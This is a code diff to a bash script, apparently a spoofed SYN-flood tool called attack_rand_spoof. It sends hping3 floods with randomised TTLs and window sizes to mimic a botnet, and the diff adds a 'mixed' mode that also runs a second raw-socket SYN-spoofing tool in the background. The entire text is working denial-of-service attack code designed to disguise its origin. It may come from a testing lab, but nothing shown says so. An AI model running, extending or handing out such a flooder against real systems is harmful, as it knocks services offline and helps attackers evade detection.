@@ -6,7 +6,10 @@
 # mode varied: each worker uses its own TTL and window size, the way a botnet
 #              of different operating systems and hop counts would look.
 #
-# Usage: ./attack_rand_spoof [targets_file] [duration_seconds] [fixed|varied] [workers_per_target]
+# mode mixed:  the varied hping3 workers plus attack_raw_spoof, a second tool
+#              with its own TCP option orders (needs it beside this script).
+#
+# Usage: ./attack_rand_spoof [targets_file] [duration_seconds] [fixed|varied|mixed] [workers_per_target]
 
 TARGETS_FILE="${1:-/root/targets.txt}"
 DURATION="${2:-150}"
@@ -18,6 +21,14 @@ TTLS=(32 48 53 57 64 109 117 121 128 245)
 WINDOWS=(512 1024 5840 8192 14600 29200 64240 65535)
 
 PIDS=()
+if [ "$MODE" = mixed ]; then
+    # Second attack tool: raw socket SYNs with their own TTLs, windows and
+    # TCP option orders. The hping3 workers below run varied alongside it.
+    python3 /usr/local/bin/attack_raw_spoof "$TARGETS_FILE" "$DURATION" "$WORKERS" \
+        > /tmp/rand_spoof_raw.log 2>&1 &
+    PIDS+=($!)
+    MODE=varied
+fi
 i=0
 for target in "${TARGETS[@]}"; do
     dst_ip="${target%%:*}"
